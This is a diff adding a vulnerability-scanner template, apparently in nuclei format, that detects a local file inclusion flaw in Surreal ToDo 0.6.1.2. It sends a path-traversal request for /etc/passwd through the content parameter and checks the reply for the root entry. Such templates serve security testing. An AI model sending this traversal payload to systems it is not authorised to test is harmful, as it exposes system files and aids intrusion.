@@ -1,0 +1,31 @@
+id: surrealtodo-lfi
+name: Surreal ToDo 0.6.1.2 - Local File Inclusion
+author: arafatansari
+severity: high
+description: Surreal ToDo 0.6.1.2 is vulnerable to local file inclusion via index.php and the content parameter.
+tags:
+- surreal
+- lfi
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/45826
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /index.php?content=../../../../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0)
+  - type: status
+    status:
+    - 200
